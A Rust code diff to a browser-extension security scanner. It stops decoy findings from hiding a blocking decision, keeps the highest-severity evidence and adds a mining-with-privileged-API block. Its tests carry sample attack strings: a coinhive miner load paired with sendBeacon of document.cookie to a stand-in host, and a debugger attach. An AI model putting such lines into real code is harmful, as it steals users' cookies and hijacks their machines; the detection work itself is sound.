@@ -203,9 +203,35 @@ fn snippet(bytes: &[u8], index: usize) -> String {
         .to_string()
 }
 
+/// Evidence retained for the review. It bounds the report, never the scan:
+/// every file is evaluated for signals regardless of how many findings were
+/// kept, so decoy findings cannot hide the combination that blocks a package.
+const MAX_EVIDENCE_FINDINGS: usize = 40;
+
+/// Keep the strongest evidence when the list is full, so a package cannot
+/// bury the reason it was blocked under harmless low-level findings.
+fn keep_evidence(findings: &mut Vec<SecurityFinding>, finding: SecurityFinding) {
+    if findings.len() < MAX_EVIDENCE_FINDINGS {
+        findings.push(finding);
+        return;
+    }
+    let weakest = findings
+        .iter()
+        .enumerate()
+        .min_by_key(|(_, existing)| existing.level)
+        .map(|(index, _)| index);
+    if let Some(index) = weakest {
+        if finding.level > findings[index].level {
+            findings[index] = finding;
+        }
+    }
+}
+
 /// Scan JavaScript/HTML text and the adapted manifest for signals.
 pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> SecurityReport {
     let mut findings: Vec<SecurityFinding> = Vec::new();
+    let mut signals = 0usize;
+    let mut level = SecurityLevel::None;
     // Per file, where each category was seen. A bundle is often one huge
     // file; same-file is not the same as same-handler, so combinations use
     // byte distance as a cheap proximity signal.
@@ -235,21 +261,20 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
             if !seen.insert((rule.id.to_string(), path.clone())) {
                 continue;
             }
-            findings.push(SecurityFinding {
-                id: rule.id.into(),
-                category: rule.category.into(),
-                level: rule.level,
-                file: Some(path.clone()),
-                line: Some(line_of(&lower, index)),
-                evidence: format!("{needle} … {}", snippet(&lower, index)),
-                explanation: rule.explanation.into(),
-            });
-            if findings.len() >= 40 {
-                break;
-            }
-        }
-        if findings.len() >= 40 {
-            break;
+            signals += 1;
+            level = level.max(rule.level);
+            keep_evidence(
+                &mut findings,
+                SecurityFinding {
+                    id: rule.id.into(),
+                    category: rule.category.into(),
+                    level: rule.level,
+                    file: Some(path.clone()),
+                    line: Some(line_of(&lower, index)),
+                    evidence: format!("{needle} … {}", snippet(&lower, index)),
+                    explanation: rule.explanation.into(),
+                },
+            );
         }
     }
 
@@ -278,21 +303,25 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
     }
     .to_ascii_lowercase();
     if csp_allows_remote_script(&csp) {
-        findings.push(SecurityFinding {
-            id: "remote-csp".into(),
-            category: "remote_code".into(),
-            level: SecurityLevel::High,
-            file: Some("manifest.json".into()),
-            line: None,
-            evidence: "content_security_policy allows remote script sources".into(),
-            explanation: "Chrome extension policy forbids remote script; the engine would block it or the page would not load it".into(),
-        });
+        signals += 1;
+        level = level.max(SecurityLevel::High);
+        keep_evidence(
+            &mut findings,
+            SecurityFinding {
+                id: "remote-csp".into(),
+                category: "remote_code".into(),
+                level: SecurityLevel::High,
+                file: Some("manifest.json".into()),
+                line: None,
+                evidence: "content_security_policy allows remote script sources".into(),
+                explanation: "Chrome extension policy forbids remote script; the engine would block it or the page would not load it".into(),
+            },
+        );
     }
 
     // Combination rules. These are the difference between "uses eval" and
     // "reads keys and posts them somewhere".
     let mut blocked = false;
-    let mut level = SecurityLevel::None;
     let mut escalated = Vec::new();
     for (path, by_category) in &positions {
         // 2 KiB is roughly one minified module. A keydown listener and the
@@ -328,6 +357,7 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
         if mining {
             let exfil =
                 by_category.contains_key("exfiltration") || by_category.contains_key("remote_code");
+            let privileged = by_category.contains_key("privilege");
             if exfil {
                 blocked = true;
                 escalated.push((
@@ -335,6 +365,14 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
                     path,
                     SecurityLevel::Blocked,
                     "a known mining service is combined with remote code or data exfiltration",
+                ));
+            } else if privileged {
+                blocked = true;
+                escalated.push((
+                    "mining-privilege",
+                    path,
+                    SecurityLevel::Blocked,
+                    "a known mining service is combined with a privileged API",
                 ));
             } else {
                 escalated.push((
@@ -344,9 +382,6 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
                     "references a known browser-mining service",
                 ));
             }
-            if by_category.contains_key("privilege") {
-                blocked = true;
-            }
         }
     }
 
@@ -354,28 +389,30 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
         if !seen.insert((id.to_string(), path.clone())) {
             continue;
         }
-        findings.push(SecurityFinding {
-            id: id.into(),
-            category: "combination".into(),
-            level: severity,
-            file: Some(path.clone()),
-            line: None,
-            evidence: explanation.into(),
-            explanation: "multiple signals in one file; review the evidence before installing"
-                .into(),
-        });
+        signals += 1;
+        level = level.max(severity);
+        keep_evidence(
+            &mut findings,
+            SecurityFinding {
+                id: id.into(),
+                category: "combination".into(),
+                level: severity,
+                file: Some(path.clone()),
+                line: None,
+                evidence: explanation.into(),
+                explanation: "multiple signals in one file; review the evidence before installing"
+                    .into(),
+            },
+        );
     }
 
-    for finding in &findings {
-        level = level.max(finding.level);
-    }
     if blocked {
         level = SecurityLevel::Blocked;
     } else if level == SecurityLevel::Blocked {
         level = SecurityLevel::Critical;
     }
 
-    let summary = if findings.is_empty() {
+    let summary = if signals == 0 {
         "No behavioural signal in the scanned files. This is not a guarantee of safety.".into()
     } else {
         let mut by_category: BTreeMap<&str, usize> = BTreeMap::new();
@@ -386,9 +423,13 @@ pub fn scan(files: &BTreeMap<String, Vec<u8>>, manifest: &serde_json::Value) -> 
             .into_iter()
             .map(|(category, count)| format!("{category}×{count}"))
             .collect();
+        let shown = if signals > findings.len() {
+            format!("{} highest-severity of {signals}", findings.len())
+        } else {
+            format!("{signals}")
+        };
         format!(
-            "{} signal(s): {}. Signals can be legitimate; review the evidence.",
-            findings.len(),
+            "{shown} signal(s): {}. Signals can be legitimate; review the evidence.",
             parts.join(", ")
         )
     };
@@ -448,6 +489,64 @@ mod tests {
             .findings
             .iter()
             .any(|f| f.id == "keylogging-exfiltration"));
+    }
+
+    #[test]
+    fn decoy_findings_do_not_stop_the_blocking_decision() {
+        // Paths sort before the miner file, so a cap that stops the scan when
+        // the evidence list fills lets an attacker hide the blocking
+        // combination behind harmless one-rule files.
+        let mut files = BTreeMap::new();
+        for index in 0..40 {
+            files.insert(
+                format!("a{index:02}.js"),
+                b"addEventListener('keyup', () => {});".to_vec(),
+            );
+        }
+        files.insert(
+            "z-miner.js".into(),
+            b"importScripts('https://coinhive.com/lib/miner.js'); navigator.sendBeacon('https://collect.test', document.cookie);".to_vec(),
+        );
+        let report = scan(&files, &serde_json::json!({}));
+        assert!(report.blocked);
+        assert_eq!(report.level, SecurityLevel::Blocked);
+    }
+
+    #[test]
+    fn decoy_findings_do_not_hide_a_high_signal() {
+        let mut files = BTreeMap::new();
+        for index in 0..40 {
+            files.insert(
+                format!("a{index:02}.js"),
+                b"addEventListener('keyup', () => {});".to_vec(),
+            );
+        }
+        files.insert(
+            "z-remote.js".into(),
+            b"importScripts('https://cdn.example/x.js');".to_vec(),
+        );
+        let report = scan(&files, &serde_json::json!({}));
+        assert_eq!(report.level, SecurityLevel::High);
+        assert!(report.findings.iter().any(|f| f.id == "remote-script"));
+    }
+
+    #[test]
+    fn decoy_findings_do_not_hide_the_mining_privilege_reason() {
+        let mut files = BTreeMap::new();
+        for index in 0..40 {
+            files.insert(
+                format!("a{index:02}.js"),
+                b"importScripts('https://cdn.example/x.js');".to_vec(),
+            );
+        }
+        files.insert(
+            "z-mining.js".into(),
+            b"const host = 'coinhive.com'; chrome.debugger.attach({tabId: 1});".to_vec(),
+        );
+        let report = scan(&files, &serde_json::json!({}));
+        assert!(report.blocked);
+        assert_eq!(report.level, SecurityLevel::Blocked);
+        assert!(report.findings.iter().any(|f| f.id == "mining-privilege"));
     }
 
     #[test]
